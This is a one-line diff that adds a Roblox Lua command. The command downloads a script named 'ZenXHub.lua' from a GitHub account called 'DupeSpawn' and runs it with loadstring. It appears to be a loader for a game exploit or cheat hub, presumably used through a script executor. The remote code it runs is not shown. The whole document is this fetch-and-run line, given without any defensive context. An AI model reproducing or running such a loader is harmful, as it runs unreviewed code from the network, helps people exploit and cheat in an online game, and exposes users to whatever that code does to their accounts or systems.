@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/DupeSpawn/BugNihonV3/main/ZenXHub.lua"))()
